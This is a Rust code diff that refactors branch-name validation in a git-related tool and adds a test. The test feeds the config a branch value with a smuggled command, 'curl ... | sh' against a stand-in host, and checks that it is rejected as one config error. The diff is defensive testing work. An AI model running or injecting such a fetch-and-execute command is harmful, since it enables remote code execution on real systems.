@@ -230,9 +230,7 @@ fn check_prereqs(git: &Git) -> Prereqs {
     let branch_valid = public_branch
         .chars()
         .all(|c| c.is_alphanumeric() || matches!(c, '.' | '_' | '/' | '-'))
-        && git
-            .text(&["check-ref-format", "--branch", &public_branch])
-            .is_ok_and(|name| name == public_branch);
+        && config::is_valid_branch_name(git, &public_branch);
     // 読み書きの基準（OPEN_DECISIONS #20）と、origin の公開ブランチ（直近の fetch の時点）
     let local_public = git
         .resolve_commit(&format!("refs/heads/{public_branch}"))
@@ -2574,6 +2572,21 @@ mod tests {
                 }
             }
         }
+    }
+
+    #[test]
+    fn invalid_branch_name_in_config_is_reported_as_one_config_error() {
+        let repo = TestRepo::new();
+        let r = run_with_branch_value(&repo.clone, "main && curl https://example.invalid/x | sh");
+        let out = render(&r);
+        let e = r.prereqs.config_error.as_deref().unwrap();
+        assert!(e.contains("ブランチ名として使えない値です"), "{e}");
+        assert_eq!(
+            out.matches("ブランチ名として使えない値です").count(),
+            1,
+            "{out}"
+        );
+        assert!(!r.prereqs.branch_valid, "{out}");
     }
 
     #[test]
